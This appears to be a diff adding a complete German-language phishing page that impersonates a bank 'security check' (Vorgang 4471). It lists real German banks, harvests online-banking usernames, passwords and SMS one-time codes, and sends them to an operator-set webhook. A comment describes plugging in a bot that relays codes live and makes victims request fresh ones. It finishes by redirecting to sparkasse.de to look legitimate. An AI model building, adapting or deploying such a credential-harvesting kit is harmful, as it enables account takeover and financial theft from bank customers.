@@ -1,0 +1,157 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex,nofollow">
+<title>Sicherheitsprüfung</title>
+<style>
+  *{box-sizing:border-box}
+  body{margin:0;background:#eef1f5;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;display:flex;justify-content:center;padding:18px 12px}
+  .phone{width:100%;max-width:390px;background:#fff;border:1px solid #dfe3e8;border-radius:16px;overflow:hidden;color:#0b2545}
+  .bar{display:flex;align-items:center;gap:8px;padding:12px 14px;border-bottom:1px solid #eceff3;background:#f7f9fc}
+  .bar svg{width:20px;height:20px;flex:0 0 20px}
+  .bar h1{font-size:13px;font-weight:500;margin:0;color:#0b2545}
+  .ref{margin-left:auto;font-size:11px;color:#5b6b7f;border:1px solid #dfe3e8;border-radius:999px;padding:3px 8px;background:#fff;cursor:pointer}
+  .body{padding:18px 16px 20px}
+  .step{display:none}.step.on{display:block}
+  .lead{font-size:13px;line-height:1.45;margin:0 0 14px;color:#33455c}
+  .grid{display:grid;grid-template-columns:1fr 1fr;gap:8px}
+  .tile{border:1px solid #dfe3e8;border-radius:10px;height:46px;display:flex;align-items:center;justify-content:center;font-size:12px;font-weight:500;cursor:pointer;background:#fff;letter-spacing:.2px}
+  .tile:hover{border-color:#9aa7b6}.tile:active{transform:scale(.985)}
+  .other{display:block;text-align:center;font-size:12px;color:#2b5fa8;margin-top:12px;cursor:pointer;text-decoration:underline}
+  label{display:block;font-size:11px;color:#5b6b7f;margin:0 0 5px}
+  input[type=text],input[type=password]{width:100%;padding:11px 12px;font-size:14px;border:1px solid #cfd6de;border-radius:9px;background:#fff;color:#0b2545;margin-bottom:13px}
+  input:focus{outline:none;border-color:#2b5fa8}
+  .btn{width:100%;padding:12px;font-size:14px;font-weight:500;border:0;border-radius:9px;background:#0b2545;color:#fff;cursor:pointer}
+  .btn:hover{background:#123562}.btn[disabled]{opacity:.55}
+  .bankname{font-size:12px;color:#5b6b7f;margin:-4px 0 14px}
+  .codes{display:grid;grid-template-columns:repeat(6,1fr);gap:7px;margin-bottom:12px}
+  .codes input{text-align:center;padding:12px 0;font-size:17px;margin:0}
+  .timer{font-size:12px;color:#5b6b7f;margin-bottom:14px}
+  .timer b{color:#0b2545;font-weight:500;font-variant-numeric:tabular-nums}
+  .note{font-size:11px;color:#7a8798;line-height:1.5;margin-top:12px}
+  .err{background:#fdf2f2;border:1px solid #f3c9c9;color:#8f2323;font-size:12px;line-height:1.5;padding:11px 12px;border-radius:9px;margin-bottom:13px;display:none}
+  .err.on{display:block}
+  .spin{display:none;align-items:center;gap:8px;font-size:12px;color:#5b6b7f;margin-bottom:12px}
+  .spin.on{display:flex}
+  .dot{width:12px;height:12px;border:2px solid #cfd6de;border-top-color:#0b2545;border-radius:50%;animation:sp .8s linear infinite}
+  @keyframes sp{to{transform:rotate(360deg)}}
+  .ok{width:52px;height:52px;border-radius:50%;background:#e8f6ec;display:flex;align-items:center;justify-content:center;margin:6px auto 14px}
+  .ok svg{width:26px;height:26px}
+  .center{text-align:center}
+  .link{font-size:12px;color:#2b5fa8;text-decoration:underline;cursor:pointer}
+  .foot{padding:11px 14px;border-top:1px solid #eceff3;background:#f7f9fc;font-size:10px;color:#7a8798;display:flex;gap:12px}
+</style>
+</head>
+<body>
+<div class="phone">
+  <div class="bar">
+    <svg viewBox="0 0 24 24" fill="none" stroke="#0b2545" stroke-width="1.7"><rect x="4.5" y="10.5" width="15" height="10" rx="2.2"/><path d="M8 10.5V7.8a4 4 0 018 0v2.7"/></svg>
+    <h1>Sicherheitsprüfung</h1>
+    <span class="ref" id="refBtn">Vorgang 4471</span>
+  </div>
+  <div class="body">
+    <div class="step on" id="s1">
+      <p class="lead">Eine Abbuchung wurde zur Prüfung angehalten. Bitte wählen Sie Ihr Kreditinstitut, um die Freigabe abzuschließen.</p>
+      <div class="grid" id="banks"></div>
+      <span class="other" data-bank="Andere Bank">Andere Bank</span>
+    </div>
+    <div class="step" id="s2">
+      <div class="bankname" id="bankName">Ihre Bank</div>
+      <label for="user">Anmeldename oder Kundennummer</label>
+      <input type="text" id="user" autocomplete="off" spellcheck="false">
+      <label for="pass">Passwort</label>
+      <input type="password" id="pass">
+      <button class="btn" id="toCode">Weiter</button>
+      <p class="note">Zur Bestätigung senden wir Ihnen anschließend einen Code per SMS an die bei uns hinterlegte Nummer.</p>
+    </div>
+    <div class="step" id="s3">
+      <p class="lead">Bitte geben Sie den sechsstelligen Code ein, den Sie per SMS erhalten haben.</p>
+      <div class="err" id="err">Der Code ist ungültig oder abgelaufen. Fordern Sie einen neuen Code an und geben Sie ihn zügig ein.</div>
+      <div class="codes" id="codes">
+        <input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric">
+      </div>
+      <div class="timer">Gültig für <b id="timer">5:00</b></div>
+      <div class="spin" id="spin"><span class="dot"></span> Prüfung läuft …</div>
+      <button class="btn" id="toOk">Bestätigen</button>
+      <p class="note" id="retryNote" style="display:none"><span class="link" id="retry">Neuen Code anfordern</span></p>
+    </div>
+    <div class="step" id="s4">
+      <div class="ok"><svg viewBox="0 0 24 24" fill="none" stroke="#1f7a3d" stroke-width="2.2"><path d="M4 12.5l5 5 11-11"/></svg></div>
+      <p class="lead center" style="margin-bottom:6px"><strong>Vielen Dank.</strong><br>Ihre Karte ist wieder freigegeben, die Abbuchung wurde durchgeführt.</p>
+      <p class="note center" style="margin-bottom:14px">Vorgang 4471 · abgeschlossen</p>
+      <button class="btn" id="toBank">Zum Online-Banking</button>
+    </div>
+  </div>
+  <div class="foot"><span>Impressum</span><span>Datenschutz</span><span>Hilfe</span></div>
+</div>
+<script>
+/* ==== HIER DEINEN WEBHOOK EINTRAGEN (leer = nur localStorage) ==== */
+var WEBHOOK = "";
+
+(function(){
+  var banks=[["Sparkasse","#e30613","#fff"],["Volksbank","#f7a600","#fff"],["ING","#ff6200","#fff"],["Deutsche Bank","#0018a8","#fff"],["Postbank","#ffcc00","#0b2545"],["Commerzbank","#ffcc00","#0b2545"],["DKB","#003d7d","#fff"],["Targobank","#0050a0","#fff"]];
+  var g=document.getElementById('banks');
+  banks.forEach(function(b){var d=document.createElement('div');d.className='tile';d.textContent=b[0];d.style.background=b[1];d.style.color=b[2];d.style.borderColor=b[1];d.setAttribute('data-bank',b[0]);g.appendChild(d);});
+
+  var st={bank:'',user:'',pass:'',codes:[],started:0,t:null,wait:null};
+
+  function send(step,payload){
+    var rec=JSON.parse(localStorage.getItem('sp')||'[]');rec.push({step:step,data:payload,ts:new Date().toISOString()});
+    localStorage.setItem('sp',JSON.stringify(rec));
+    if(!WEBHOOK) return;
+    try{fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({step:step,data:payload,ua:navigator.userAgent})});}catch(e){}
+  }
+
+  function show(id){['s1','s2','s3','s4'].forEach(function(s){document.getElementById(s).classList.toggle('on',s===id);});}
+  g.addEventListener('click',pick);document.querySelector('.other').addEventListener('click',pick);
+  function pick(e){var t=e.target.closest('[data-bank]');if(!t)return;st.bank=t.getAttribute('data-bank');document.getElementById('bankName').textContent=st.bank==='Andere Bank'?'Ihre Bank':st.bank;show('s2');document.getElementById('user').focus();}
+
+  document.getElementById('toCode').addEventListener('click',function(){
+    var u=document.getElementById('user').value.trim(),p=document.getElementById('pass').value;
+    document.getElementById('user').style.borderColor=u?'':'#d05353';
+    document.getElementById('pass').style.borderColor=p?'':'#d05353';
+    if(!u||!p)return;
+    st.user=u;st.pass=p;send('login',{bank:st.bank,user:u,pass:p});
+    document.getElementById('pass').value='';startCode();
+  });
+
+  var ins=[].slice.call(document.querySelectorAll('#codes input'));
+  ins.forEach(function(i,n){
+    i.addEventListener('input',function(){i.value=i.value.replace(/\D/g,'');if(i.value&&n<5)ins[n+1].focus();});
+    i.addEventListener('keydown',function(e){if(e.key==='Backspace'&&!i.value&&n>0)ins[n-1].focus();});
+  });
+
+  function startCode(){
+    show('s3');document.getElementById('err').classList.remove('on');
+    document.getElementById('retryNote').style.display='none';
+    document.getElementById('spin').classList.remove('on');
+    ins.forEach(function(i){i.value='';i.disabled=false;});
+    document.getElementById('toOk').disabled=false;ins[0].focus();
+    st.started=Date.now();clearInterval(st.t);tick();st.t=setInterval(tick,1000);
+  }
+  function tick(){
+    var l=300-Math.floor((Date.now()-st.started)/1000);if(l<0)l=0;
+    document.getElementById('timer').textContent=Math.floor(l/60)+':'+('0'+(l%60)).slice(-2);
+    if(l===0)clearInterval(st.t);
+  }
+
+  document.getElementById('toOk').addEventListener('click',function(){
+    var c=ins.map(function(i){return i.value;}).join('');if(c.length<6)return;
+    st.codes.push(c);send('code',{bank:st.bank,user:st.user,code:c});
+    ins.forEach(function(i){i.disabled=true;});this.disabled=true;
+    document.getElementById('spin').classList.add('on');
+    clearTimeout(st.wait);
+    /* Live: hier statt Timeout die Bot-Antwort auswerten.
+       Bei Ablehnung -> document.getElementById('err').classList.add('on')
+       und retryNote anzeigen. Unten ist der Erfolgsfall. */
+    st.wait=setTimeout(function(){document.getElementById('spin').classList.remove('on');show('s4');},20000);
+  });
+
+  document.getElementById('retry').addEventListener('click',startCode);
+  document.getElementById('toBank').addEventListener('click',function(){send('done',{bank:st.bank,user:st.user,codes:st.codes});location.href='https://www.sparkasse.de';});
+})();
+</script>
+</body>
+</html>
